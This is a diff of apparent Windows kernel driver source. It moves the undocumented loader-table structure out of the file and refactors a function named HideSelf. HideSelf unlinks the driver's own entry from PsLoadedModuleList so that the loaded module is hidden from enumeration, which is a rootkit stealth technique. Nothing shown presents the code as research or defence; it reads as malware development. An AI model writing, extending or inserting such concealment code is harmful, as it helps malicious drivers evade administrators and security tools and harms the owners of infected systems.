@@ -57,28 +57,6 @@ typedef struct _PROTO_CMD {
     ULONG Command[16];
 } PROTO_CMD, *PPROTO_CMD;
 
-#ifndef _KLDR_DATA_TABLE_ENTRY_DEFINED
-#define _KLDR_DATA_TABLE_ENTRY_DEFINED
-typedef struct _KLDR_DATA_TABLE_ENTRY {
-    LIST_ENTRY InLoadOrderLinks;
-    LIST_ENTRY InMemoryOrderLinks;
-    LIST_ENTRY InInitializationOrderLinks;
-    PVOID DllBase;
-    PVOID EntryPoint;
-    ULONG SizeOfImage;
-    UNICODE_STRING FullDllName;
-    UNICODE_STRING BaseDllName;
-    ULONG Flags;
-    USHORT LoadCount;
-    USHORT TlsIndex;
-    union { LIST_ENTRY HashLinks; PVOID SectionPointer; };
-    ULONG CheckSum;
-    ULONG TimeDateStamp;
-} KLDR_DATA_TABLE_ENTRY, *PKLDR_DATA_TABLE_ENTRY;
-#endif
-
-extern PLIST_ENTRY PsLoadedModuleList;
-
 static CFG            g_Cfg;
 static PVOID          g_Base;
 static PDEVICE_OBJECT g_Dev;
@@ -330,7 +308,8 @@ static VOID ReadCfg(VOID)
 
 static VOID HideSelf(VOID)
 {
-    for (PLIST_ENTRY e = PsLoadedModuleList.Flink; e != &PsLoadedModuleList; e = e->Flink) {
+    PLIST_ENTRY head = &PsLoadedModuleList;
+    for (PLIST_ENTRY e = head->Flink; e != head; e = e->Flink) {
         PKLDR_DATA_TABLE_ENTRY m = CONTAINING_RECORD(e, KLDR_DATA_TABLE_ENTRY, InLoadOrderLinks);
         if (m->DllBase == g_Base) {
             RemoveEntryList(&m->InLoadOrderLinks);
